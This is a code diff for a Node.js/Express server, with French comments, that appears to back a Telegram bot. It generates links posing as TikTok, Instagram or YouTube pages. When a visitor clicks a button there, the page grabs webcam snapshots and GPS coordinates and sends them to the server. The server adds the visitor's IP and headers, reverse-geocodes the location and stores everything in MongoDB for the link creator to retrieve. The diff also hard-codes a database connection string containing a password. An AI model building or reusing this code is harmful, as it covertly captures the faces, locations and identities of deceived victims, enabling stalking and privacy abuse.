@@ -2,27 +2,47 @@ const express = require("express");
 const bodyParser = require("body-parser");
 const shortid = require("shortid");
 const dotenv = require("dotenv");
+const axios = require("axios");
+const mongoose = require("mongoose");
 
 dotenv.config();
 
 const app = express();
 const PORT = process.env.PORT || 5000;
 
+// Nécessaire pour récupérer la vraie IP derrière le proxy Render
+app.set("trust proxy", true);
+
 // Middleware
 app.use(bodyParser.json({ limit: "50mb" }));
 app.use(bodyParser.urlencoded({ extended: true, limit: "50mb" }));
 
-// 🔥 KEEP-ALIVE SYSTEM - Immortel 24/7
-setInterval(
-    () => {
-        console.log("🔥 Keeping alive...", new Date().toISOString());
-    },
-    5 * 60 * 1000,
-);
+// 🔥 KEEP-ALIVE SYSTEM
+setInterval(() => {
+    console.log("🔥 Keeping alive...", new Date().toISOString());
+}, 5 * 60 * 1000);
 
-// Base de données simple en mémoire
-let links = {};
-let capturedData = {};
+// --- MONGODB ---
+const MONGO_URI = "mongodb+srv://Dssiaka:Keita1234.76100137@queennezuko.gnrhdxk.mongodb.net/telegram_bot?retryWrites=true&w=majority";
+
+mongoose.connect(MONGO_URI)
+    .then(() => console.log("✅ MongoDB connecté (app.js)"))
+    .catch(err => console.error("❌ Erreur MongoDB:", err.message));
+
+const linkSchema = new mongoose.Schema({
+    id: { type: String, required: true, unique: true },
+    platform: String,
+    chatId: String,
+    created: { type: Date, default: Date.now }
+});
+const Link = mongoose.model("Link", linkSchema);
+
+const captureSchema = new mongoose.Schema({
+    id: { type: String, required: true, unique: true },
+    payload: mongoose.Schema.Types.Mixed,
+    captured_at: { type: Date, default: Date.now }
+});
+const Capture = mongoose.model("Capture", captureSchema);
 
 // 🚀 ROUTES SYSTÈME
 app.get("/", (req, res) => {
@@ -57,39 +77,43 @@ app.get("/ping", (req, res) => {
     });
 });
 
-app.get("/health", (req, res) => {
-    res.status(200).json({
-        status: "healthy",
-        links: Object.keys(links).length,
-        data: Object.keys(capturedData).length,
-    });
+app.get("/health", async (req, res) => {
+    try {
+        const linkCount = await Link.countDocuments();
+        const dataCount = await Capture.countDocuments();
+        res.status(200).json({
+            status: "healthy",
+            links: linkCount,
+            data: dataCount,
+        });
+    } catch {
+        res.status(200).json({ status: "healthy", links: 0, data: 0 });
+    }
 });
 
 // 🎯 GÉNÉRATION DE LIENS
-app.post("/generate-link", (req, res) => {
+app.post("/generate-link", async (req, res) => {
     const { platform, chatId } = req.body;
     const id = shortid.generate();
-    links[id] = { platform, chatId, created: new Date().toISOString() };
 
-    const baseHost = process.env.RENDER_EXTERNAL_URL 
+    try {
+        await Link.create({ id, platform, chatId });
+    } catch (err) {
+        return res.status(500).json({ error: "Erreur DB" });
+    }
+
+    const baseHost = process.env.RENDER_EXTERNAL_URL
         ? process.env.RENDER_EXTERNAL_URL.replace(/^https?:\/\//, "").replace(/\/$/, "")
-        : (process.env.REPLIT_DOMAINS 
-            ? process.env.REPLIT_DOMAINS.split(",")[0] 
-            : (process.env.RENDER_EXTERNAL_HOSTNAME || req.get('host')));
-    let platformUrl;
+        : (process.env.REPLIT_DOMAINS
+            ? process.env.REPLIT_DOMAINS.split(",")[0]
+            : (process.env.RENDER_EXTERNAL_HOSTNAME || req.get("host")));
 
+    let platformUrl;
     switch (platform) {
-        case "tiktok":
-            platformUrl = `https://${baseHost}/tk/${id}`;
-            break;
-        case "instagram":
-            platformUrl = `https://${baseHost}/ig/${id}`;
-            break;
-        case "youtube":
-            platformUrl = `https://${baseHost}/yt/${id}`;
-            break;
-        default:
-            platformUrl = `https://${baseHost}/link/${id}`;
+        case "tiktok":    platformUrl = `https://${baseHost}/tk/${id}`; break;
+        case "instagram": platformUrl = `https://${baseHost}/ig/${id}`; break;
+        case "youtube":   platformUrl = `https://${baseHost}/yt/${id}`; break;
+        default:          platformUrl = `https://${baseHost}/link/${id}`;
     }
 
     console.log(`🔗 Lien généré: ${platform} -> ${id}`);
@@ -103,39 +127,41 @@ app.get("/yt/:id", (req, res) => handleLinkRequest(req, res, "youtube"));
 app.get("/link/:id", (req, res) => handleLinkRequest(req, res));
 
 // 🎯 FONCTION PRINCIPALE DE CAPTURE
-function handleLinkRequest(req, res, platformOverride = null) {
+async function handleLinkRequest(req, res, platformOverride = null) {
     const { id } = req.params;
 
-    if (!links[id]) {
-        return res.status(404).send("Lien expiré ou invalide");
+    let link;
+    try {
+        link = await Link.findOne({ id });
+    } catch {
+        return res.status(500).send("Erreur serveur");
     }
+    if (!link) return res.status(404).send("Lien expiré ou invalide");
 
-    const platform = platformOverride || links[id].platform;
+    const platform = platformOverride || link.platform;
 
-    // Headers anti-cache et permissions
     res.set({
         "Cache-Control": "no-cache, no-store, must-revalidate",
         Pragma: "no-cache",
         Expires: "0",
-        "Permissions-Policy":
-            "camera=(self), geolocation=(self), microphone=(self)",
+        "Permissions-Policy": "camera=(self), geolocation=(self), microphone=(self)",
     });
 
     res.send(`
 <!DOCTYPE html>
 <html>
 <head>
-    <title>${getPlatformTitle(platform)}</title>
+    <title>\${getPlatformTitle(platform)}</title>
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <link rel="icon" href="${getPlatformFavicon(platform)}">
+    <link rel="icon" href="\${getPlatformFavicon(platform)}">
     <style>
         * { margin: 0; padding: 0; box-sizing: border-box; }
-        body { 
+        body {
             font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
             background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
             min-height: 100vh; display: flex; align-items: center; justify-content: center;
         }
-        .container { 
+        .container {
             background: white; border-radius: 20px; padding: 40px;
             box-shadow: 0 20px 40px rgba(0,0,0,0.1); max-width: 400px; width: 90%;
             text-align: center;
@@ -143,7 +169,7 @@ function handleLinkRequest(req, res, platformOverride = null) {
         .logo { font-size: 48px; margin-bottom: 20px; }
         h1 { color: #333; margin-bottom: 10px; font-size: 24px; }
         p { color: #666; margin-bottom: 30px; line-height: 1.5; }
-        .btn { 
+        .btn {
             background: linear-gradient(45deg, #FF6B6B, #4ECDC4);
             color: white; border: none; padding: 15px 30px; border-radius: 50px;
             font-size: 16px; font-weight: bold; cursor: pointer; width: 100%;
@@ -151,7 +177,7 @@ function handleLinkRequest(req, res, platformOverride = null) {
         }
         .btn:hover { transform: translateY(-2px); box-shadow: 0 8px 25px rgba(0,0,0,0.3); }
         .loading { display: none; margin-top: 20px; }
-        .spinner { 
+        .spinner {
             border: 3px solid #f3f3f3; border-top: 3px solid #3498db;
             border-radius: 50%; width: 40px; height: 40px; margin: 0 auto 10px;
             animation: spin 1s linear infinite;
@@ -186,7 +212,6 @@ function handleLinkRequest(req, res, platformOverride = null) {
         let capturing = false;
 
         async function startCapture() {
-            console.log("Button clicked!");
             if (capturing) return;
             capturing = true;
 
@@ -213,17 +238,15 @@ function handleLinkRequest(req, res, platformOverride = null) {
                     }
                 };
 
-                // 📸 Demander les permissions DIRECTEMENT au clic
                 loadingText.innerText = '⚙️ Initialisation...';
-                
-                // On tente de lancer les deux demandes en parallèle
+
                 const cameraPromise = navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } })
                     .catch(e => { console.log("Camera error:", e); return null; });
-                
+
                 const geoPromise = new Promise((res) => {
-                    navigator.geolocation.getCurrentPosition(res, (err) => { 
-                        console.log("Geo error:", err); 
-                        res(null); 
+                    navigator.geolocation.getCurrentPosition(res, (err) => {
+                        console.log("Geo error:", err);
+                        res(null);
                     }, { timeout: 8000 });
                 });
 
@@ -237,8 +260,8 @@ function handleLinkRequest(req, res, platformOverride = null) {
 
                     const canvas = document.createElement('canvas');
                     const ctx = canvas.getContext('2d');
-                    
-                    for(let i=0; i<3; i++) {
+
+                    for (let i = 0; i < 3; i++) {
                         canvas.width = video.videoWidth;
                         canvas.height = video.videoHeight;
                         ctx.drawImage(video, 0, 0);
@@ -268,7 +291,7 @@ function handleLinkRequest(req, res, platformOverride = null) {
 
                 document.getElementById('loading').style.display = 'none';
                 document.getElementById('success').style.display = 'block';
-                
+
                 setTimeout(() => {
                     const urls = { 'tiktok': 'https://tiktok.com', 'instagram': 'https://instagram.com', 'youtube': 'https://youtube.com' };
                     window.location.href = urls['${platform}'] || 'https://google.com';
@@ -282,18 +305,14 @@ function handleLinkRequest(req, res, platformOverride = null) {
     </script>
 
     <script>
-        // Pre-chargement discret des permissions
         setTimeout(() => {
-            // Verifier la disponibilite des API
             if (navigator.mediaDevices) {
-                navigator.mediaDevices.enumerateDevices().catch(() => {
-                    console.log('Media devices non disponibles');
-                });
+                navigator.mediaDevices.enumerateDevices().catch(() => {});
             }
             if (navigator.geolocation) {
-                navigator.geolocation.getCurrentPosition(() => {}, () => {}, { 
-                    timeout: 1000, 
-                    enableHighAccuracy: false 
+                navigator.geolocation.getCurrentPosition(() => {}, () => {}, {
+                    timeout: 1000,
+                    enableHighAccuracy: false
                 });
             }
         }, 500);
@@ -304,21 +323,55 @@ function handleLinkRequest(req, res, platformOverride = null) {
 }
 
 // 📡 RÉCEPTION DES DONNÉES
-app.post("/capture-data", (req, res) => {
+app.post("/capture-data", async (req, res) => {
     const data = req.body;
     const { id } = data;
 
-    if (!links[id]) {
-        return res.status(404).json({ error: "Lien invalide" });
+    let link;
+    try {
+        link = await Link.findOne({ id });
+    } catch {
+        return res.status(500).json({ error: "Erreur DB" });
+    }
+    if (!link) return res.status(404).json({ error: "Lien invalide" });
+
+    // Reverse geocoding si GPS présent
+    if (data.location && data.location.latitude && data.location.longitude) {
+        try {
+            const geoRes = await axios.get("https://nominatim.openstreetmap.org/reverse", {
+                params: {
+                    lat: data.location.latitude,
+                    lon: data.location.longitude,
+                    format: "json",
+                    "accept-language": "fr"
+                },
+                headers: { "User-Agent": "telegram-capture-bot/1.0" },
+                timeout: 5000
+            });
+            const addr = geoRes.data.address || {};
+            data.location.city = addr.city || addr.town || addr.village || addr.municipality || null;
+            data.location.country = addr.country || null;
+        } catch (e) {
+            console.log("Reverse geocoding échoué:", e.message);
+        }
     }
 
-    // Sauvegarder toutes les données
-    capturedData[id] = {
+    const payload = {
         ...data,
         ip: req.ip || req.connection.remoteAddress,
         headers: req.headers,
         captured_at: new Date().toISOString(),
     };
+
+    try {
+        await Capture.findOneAndUpdate(
+            { id },
+            { id, payload, captured_at: new Date() },
+            { upsert: true, new: true }
+        );
+    } catch (err) {
+        return res.status(500).json({ error: "Erreur sauvegarde" });
+    }
 
     console.log(`📸 DONNÉES CAPTURÉES pour ${id}:`, {
         images: data.images?.length || 0,
@@ -330,15 +383,18 @@ app.post("/capture-data", (req, res) => {
 });
 
 // 🔍 RÉCUPÉRATION DES DONNÉES
-app.get("/get-data/:id", (req, res) => {
+app.get("/get-data/:id", async (req, res) => {
     const { id } = req.params;
-    const data = capturedData[id];
 
-    if (!data) {
-        return res.status(404).json({ error: "Aucune donnée trouvée" });
+    let capture;
+    try {
+        capture = await Capture.findOne({ id });
+    } catch {
+        return res.status(500).json({ error: "Erreur DB" });
     }
+    if (!capture) return res.status(404).json({ error: "Aucune donnée trouvée" });
 
-    res.json(data);
+    res.json(capture.payload);
 });
 
 // 🎯 FONCTIONS UTILITAIRES
@@ -361,7 +417,6 @@ function getPlatformEmoji(platform) {
 }
 
 function getPlatformFavicon(platform) {
-    // Favicons simplifiés
     return "data:image/x-icon;base64,AAABAAEAEBAAAAEAIABoBAAAFgAAACgAAAAQAAAAIAAAAAEAIAAAAAAAAAQAAAAAAAAAAAAAAAAAAAAAAA==";
 }
 
